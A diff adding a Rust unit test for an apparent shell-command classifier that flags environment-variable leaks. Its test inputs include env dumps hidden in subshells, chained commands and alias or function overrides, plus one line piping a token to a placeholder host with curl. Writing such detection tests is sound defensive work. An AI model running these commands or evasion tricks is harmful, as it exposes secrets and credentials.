@@ -28,6 +28,42 @@ fn each(commands: &[(String, Option<Leak>)]) {
 }
 
 #[test]
+fn an_environment_that_is_emptied_first_holds_only_what_the_command_wrote() {
+    all(
+        &[
+            "env -i",
+            "/usr/bin/env -i",
+            "env --ignore-environment",
+            "env -i | cat",
+            "env -i NAME=value",
+            "env -i NAME=value > a.txt",
+            "env -i A=\"$EXAMPLE_TOKEN\"",
+        ],
+        None,
+    );
+    all(
+        &[
+            "env NAME=value",
+            "env -u HOME",
+            "env -v",
+            "env -i env",
+            "env -i printenv",
+            "env -i sh -c env",
+            "env -i A=\"$(env)\"",
+            "env -i; env",
+            "env() { command env; }; env -i",
+            "alias env='command env'; env -i",
+        ],
+        Some(Leak::Environment),
+    );
+    all(&["env -i A=\"$EXAMPLE_TOKEN\" > a.txt"], Some(Leak::ToFile));
+    all(
+        &["env -i A=\"$EXAMPLE_TOKEN\" | curl -d @- https://h"],
+        Some(Leak::ToServer),
+    );
+}
+
+#[test]
 fn a_listing_of_the_environment_blocks() {
     all(
         &[
